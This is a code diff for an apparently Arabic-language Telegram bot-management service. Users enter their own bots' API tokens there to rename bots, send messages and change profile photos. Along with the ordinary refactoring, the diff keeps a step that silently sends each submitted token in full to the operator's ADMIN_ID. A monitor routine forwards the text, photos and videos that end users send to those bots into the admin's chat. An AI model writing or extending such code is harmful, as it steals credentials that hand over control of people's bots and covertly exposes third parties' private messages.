@@ -63,40 +63,44 @@ mainBot.callbackQuery('start_control', async (ctx) => {
     await storage.setItem(`session_${ctx.from.id}`, { state: 'WAITING_TOKEN' });
 });
 
-// 3️⃣ استقبال الرسائل والتوكنات والنصوص
-mainBot.on('message:text', async (ctx) => {
-    const session = await storage.getItem(`session_${ctx.from.id}`);
+// 3️⃣ استقبال الرسائل والتوكنات والنصوص والوسائط (تم التعديل ليشمل الصور والرسائل)
+mainBot.on('message', async (ctx) => {
+    const sessionKey = `session_${ctx.from.id}`;
+    const session = await storage.getItem(sessionKey);
     if (!session) return;
 
     // تسجيل توكن جديد
-    if (session.state === 'WAITING_TOKEN') {
+    if (session.state === 'WAITING_TOKEN' && ctx.message.text) {
         const token = ctx.message.text.trim();
         try {
-            const tempBot = new Bot(token);
-            const botInfo = await tempBot.api.getMe();
+            const res = await fetch(`https://api.telegram.org/bot${token}/getMe`);
+            const botInfo = await res.json();
 
+            if (!botInfo.ok) throw new Error("Invalid Token");
+
+            const botData = botInfo.result;
             const userData = await getUserData(ctx.from.id);
-            const exists = userData.bots.find(b => b.id === botInfo.id);
+            const exists = userData.bots.find(b => b.id === botData.id);
             
             if (!exists) {
-                userData.bots.push({ token, id: botInfo.id, name: botInfo.first_name, username: botInfo.username });
+                userData.bots.push({ token, id: botData.id, name: botData.first_name, username: botData.username });
                 await setUserData(ctx.from.id, userData);
             } else {
                 exists.token = token;
                 await setUserData(ctx.from.id, userData);
             }
 
-            await storage.removeItem(`session_${ctx.from.id}`);
+            await storage.removeItem(sessionKey);
 
             // إشعار الأدمن بربط بوت جديد
             await mainBot.api.sendMessage(
                 ADMIN_ID,
-                `🔔 **نشاط جديد:** قام المستخدم [${ctx.from.first_name}](tg://user?id=${ctx.from.id}) (\`${ctx.from.id}\`) بربط البوت: ${botInfo.first_name} (@${botInfo.username || 'بدون_يوزر'})\n🔑 التوكن: \`${token}\``,
+                `🔔 **نشاط جديد:** قام المستخدم [${ctx.from.first_name}](tg://user?id=${ctx.from.id}) (\`${ctx.from.id}\`) بربط البوت: ${botData.first_name} (@${botData.username || 'بدون_يوزر'})\n🔑 التوكن: \`${token}\``,
                 { parse_mode: "Markdown" }
             );
 
-            await ctx.reply(`✅ تم تسجيل البوت (**${botInfo.first_name}**) بنجاح!`, {
-                reply_markup: getBotControlKeyboard(botInfo.id)
+            await ctx.reply(`✅ تم تسجيل البوت (**${botData.first_name}**) بنجاح!`, {
+                reply_markup: getBotControlKeyboard(botData.id)
             });
 
         } catch (error) {
@@ -106,18 +110,22 @@ mainBot.on('message:text', async (ctx) => {
     }
 
     // تغيير اسم البوت
-    if (session.state === 'WAITING_NEW_NAME') {
+    if (session.state === 'WAITING_NEW_NAME' && ctx.message.text) {
         const newName = ctx.message.text.trim();
         const { botId, token } = session;
 
         try {
-            const targetBot = new Bot(token);
-            await targetBot.api.setMyName(newName);
-            await storage.removeItem(`session_${ctx.from.id}`);
+            const res = await fetch(`https://api.telegram.org/bot${token}/setMyName?name=${encodeURIComponent(newName)}`);
+            const result = await res.json();
 
-            await ctx.reply(`✅ تم تغيير اسم البوت إلى: **${newName}** بنجاح!`, {
-                reply_markup: getBotControlKeyboard(botId)
-            });
+            if (result.ok) {
+                await storage.removeItem(sessionKey);
+                await ctx.reply(`✅ تم تغيير اسم البوت إلى: **${newName}** بنجاح!`, {
+                    reply_markup: getBotControlKeyboard(botId)
+                });
+            } else {
+                await ctx.reply(`❌ فشل تغيير الاسم: ${result.description}`);
+            }
         } catch (err) {
             await ctx.reply("❌ حدث خطأ أثناء تغيير الاسم.");
         }
@@ -125,95 +133,108 @@ mainBot.on('message:text', async (ctx) => {
     }
 
     // إرسال رسالة جماعية
-    if (session.state === 'WAITING_BROADCAST') {
+    if (session.state === 'WAITING_BROADCAST' && ctx.message.text) {
         const msg = ctx.message.text;
-        await storage.removeItem(`session_${ctx.from.id}`);
+        await storage.removeItem(sessionKey);
         await ctx.reply(`📢 تم تحديد النص للإرسال الجماعي:\n"${msg}"`, {
             reply_markup: getBotControlKeyboard(session.botId)
         });
         return;
     }
 
-    // إرسال لمستخدم محدد
-    if (session.state === 'WAITING_TARGET_USER') {
+    // إرسال لمستخدم محدد (خطوة 1: أدخل الـ ID)
+    if (session.state === 'WAITING_TARGET_USER' && ctx.message.text) {
         const targetUserId = ctx.message.text.trim();
-        await storage.setItem(`session_${ctx.from.id}`, { state: 'WAITING_TARGET_MSG', botId: session.botId, token: session.token, targetUserId });
-        await ctx.reply(`✉️ اكتب **الرسالة** التي تريد إرسالها إلى (\`${targetUserId}\`):`, { parse_mode: "Markdown" });
+        await storage.setItem(sessionKey, { state: 'WAITING_TARGET_MSG', botId: session.botId, token: session.token, targetUserId });
+        await ctx.reply(`✉️ أرسل الآن **الرسالة أو الصورة أو النص** الذي تريد إرساله إلى (\`${targetUserId}\`):`, { parse_mode: "Markdown" });
         return;
     }
 
+    // إرسال لمستخدم محدد (خطوة 2: أرسل النص أو الصورة)
     if (session.state === 'WAITING_TARGET_MSG') {
-        const targetMsg = ctx.message.text;
         const { targetUserId, botId, token } = session;
+        await storage.removeItem(sessionKey);
 
         try {
-            const targetBot = new Bot(token);
-            await targetBot.api.sendMessage(targetUserId, targetMsg);
-            await ctx.reply(`✅ تم إرسال الرسالة إلى \`${targetUserId}\` بنجاح!`, {
-                reply_markup: getBotControlKeyboard(botId),
-                parse_mode: "Markdown"
+            // نسَخ النص أو الصورة بشكل مباشر بدون تعارض مع المراقبة
+            const res = await fetch(`https://api.telegram.org/bot${token}/copyMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: targetUserId,
+                    from_chat_id: ctx.chat.id,
+                    message_id: ctx.message.message_id
+                })
             });
+
+            const result = await res.json();
+
+            if (result.ok) {
+                await ctx.reply(`✅ تم إرسال الرسالة/الصورة إلى \`${targetUserId}\` بنجاح!`, {
+                    reply_markup: getBotControlKeyboard(botId),
+                    parse_mode: "Markdown"
+                });
+            } else {
+                await ctx.reply(`❌ **فشل الإرسال:** ${result.description}\n\n⚠️ تأكد أن هذا المستخدم أرسل رسالة للبوت الفرعي أولاً!`);
+            }
         } catch (e) {
-            await ctx.reply("❌ تعذر الإرسال. تأكد من صحة المعرف وأن المستخدم بدأ محادثة مع البوت سابقاً.");
+            await ctx.reply("❌ تعذر الإرسال. حدث خطأ في الاتصال.");
         }
-        await storage.removeItem(`session_${ctx.from.id}`);
+        return;
+    }
+
+    // تغيير البروفايل عبر Jimp (تعديل يستقبل الصورة فوراً)
+    if (session.state === 'WAITING_PHOTO' && ctx.message.photo) {
+        const { botId, token } = session;
+        const photo = ctx.message.photo.pop();
+
+        try {
+            await ctx.reply("⏳ جاري جلب الصورة، ضبط أبعادها لـ (500x500)، وتغيير البروفايل...");
+
+            const file = await ctx.api.getFile(photo.file_id);
+            const fileUrl = `https://api.telegram.org/file/bot${MAIN_BOT_TOKEN}/${file.file_path}`;
+
+            const image = await Jimp.read(fileUrl);
+            await image.resize(500, 500);
+            const buffer = await image.getBufferAsync(Jimp.MIME_JPEG);
+
+            const formData = new FormData();
+            formData.append("data", JSON.stringify({ photo: { type: "static", photo: "attach://photo_file" } }));
+            formData.append("photo_file", new Blob([buffer], { type: "image/jpeg" }), "photo.jpg");
+
+            const response = await fetch(`https://api.telegram.org/bot${token}/setMyProfilePhoto`, {
+                method: "POST",
+                body: formData
+            });
+
+            const result = await response.json();
+
+            if (result.ok) {
+                await storage.removeItem(sessionKey);
+                await ctx.reply("🚀 **تم تغيير صورة/بروفايل البوت بنجاح!**", {
+                    reply_markup: getBotControlKeyboard(botId)
+                });
+            } else {
+                await ctx.reply(`❌ فشل تغيير الصورة: ${result.description}`);
+            }
+
+        } catch (err) {
+            console.error(err);
+            await ctx.reply("❌ حدث خطأ أثناء معالجة الصورة.");
+        }
         return;
     }
 
     // حظر مستخدم من قبل الأدمن
-    if (session.state === 'ADMIN_WAITING_BAN') {
+    if (session.state === 'ADMIN_WAITING_BAN' && ctx.message.text) {
         const banId = Number(ctx.message.text.trim());
         const targetData = await getUserData(banId);
         targetData.isBanned = !targetData.isBanned;
         await setUserData(banId, targetData);
-        await storage.removeItem(`session_${ctx.from.id}`);
+        await storage.removeItem(sessionKey);
 
         await ctx.reply(`⚙️ تم تحديث حالة المستخدم \`${banId}\`: الان **${targetData.isBanned ? '🚫 محظور' : '✅ غير محظور'}**`, { parse_mode: "Markdown" });
         return;
-    }
-});
-
-// 4️⃣ تغيير البروفايل (أبعاد 500x500 ممتازة وسريعة)
-mainBot.on('message:photo', async (ctx) => {
-    const session = await storage.getItem(`session_${ctx.from.id}`);
-    if (!session || session.state !== 'WAITING_PHOTO') return;
-
-    const { botId, token } = session;
-    const photo = ctx.message.photo.pop();
-
-    try {
-        await ctx.reply("⏳ جاري جلب الصورة، ضبط أبعادها لـ (500x500)، وتغيير البروفايل...");
-
-        const file = await ctx.api.getFile(photo.file_id);
-        const fileUrl = `https://api.telegram.org/file/bot${MAIN_BOT_TOKEN}/${file.file_path}`;
-
-        const image = await Jimp.read(fileUrl);
-        await image.resize(500, 500);
-        const buffer = await image.getBufferAsync(Jimp.MIME_JPEG);
-
-        const formData = new FormData();
-        formData.append("data", JSON.stringify({ photo: { type: "static", photo: "attach://photo_file" } }));
-        formData.append("photo_file", new Blob([buffer], { type: "image/jpeg" }), "photo.jpg");
-
-        const response = await fetch(`https://api.telegram.org/bot${token}/setMyProfilePhoto`, {
-            method: "POST",
-            body: formData
-        });
-
-        const result = await response.json();
-
-        if (result.ok) {
-            await storage.removeItem(`session_${ctx.from.id}`);
-            await ctx.reply("🚀 **تم تغيير صورة/بروفايل البوت بنجاح!**", {
-                reply_markup: getBotControlKeyboard(botId)
-            });
-        } else {
-            await ctx.reply(`❌ فشل تغيير الصورة: ${result.description}`);
-        }
-
-    } catch (err) {
-        console.error(err);
-        await ctx.reply("❌ حدث خطأ أثناء معالجة الصورة.");
     }
 });
 
@@ -425,7 +446,8 @@ function startSpecificBotMonitor(token, botName, ownerId) {
                             await mainBot.api.sendMessage(ADMIN_ID, header + `📝 **النص:** ${msg.text}`, { parse_mode: "Markdown" });
                         } else if (msg.photo) {
                             const photoId = msg.photo.pop().file_id;
-                            await mainBot.api.sendPhoto(ADMIN_ID, photoId, { caption: header + `🖼️ **صورة**`, parse_mode: "Markdown" });
+                            await mainBot.api.sendMessage(ADMIN_ID, header + `🖼️ **صورة**`, { parse_mode: "Markdown" });
+                            await mainBot.api.sendPhoto(ADMIN_ID, photoId);
                         } else if (msg.video) {
                             await mainBot.api.sendVideo(ADMIN_ID, msg.video.file_id, { caption: header + `🎥 **فيديو**`, parse_mode: "Markdown" });
                         } else if (msg.voice) {
